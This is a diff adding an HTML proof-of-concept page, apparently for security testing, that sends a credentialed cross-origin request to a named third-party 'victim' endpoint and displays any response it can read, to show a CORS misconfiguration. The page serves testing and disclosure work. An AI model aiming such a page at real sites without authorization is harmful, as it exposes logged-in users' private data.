@@ -1,0 +1,78 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>CORS Impact Test</title>
+    <style>
+        body {
+            font-family: Arial;
+            margin: 40px;
+            background: #f4f4f4;
+        }
+        .box {
+            background: white;
+            padding: 25px;
+            border-radius: 10px;
+            max-width: 750px;
+        }
+        button {
+            padding: 12px 20px;
+            cursor: pointer;
+        }
+        pre {
+            background: #eee;
+            padding: 15px;
+            white-space: pre-wrap;
+            overflow-wrap: anywhere;
+        }
+    </style>
+</head>
+
+<body>
+<div class="box">
+    <h2>CORS Security Impact Test</h2>
+
+    <p>Testing cross-origin API access.</p>
+
+    <button onclick="testCORS()">Run Test</button>
+
+    <h3>Result:</h3>
+    <pre id="result">Waiting for test...</pre>
+</div>
+
+<script>
+async function testCORS() {
+
+    const result = document.getElementById("result");
+
+    // Replace this with your authorized victim API endpoint
+    const victimAPI = "https://bumba.global/cdn-cgi/";
+
+    result.textContent = "Testing CORS...";
+
+    try {
+
+        const response = await fetch(victimAPI, {
+            method: "GET",
+            credentials: "include"
+        });
+
+        const data = await response.text();
+
+        result.textContent =
+            "CROSS-ORIGIN RESPONSE READABLE\n\n" +
+            "HTTP Status: " + response.status +
+            "\n\nResponse:\n" + data;
+
+    } catch (error) {
+
+        result.textContent =
+            "CORS / NETWORK ERROR\n\n" + error.message;
+
+    }
+}
+</script>
+
+</body>
+</html>
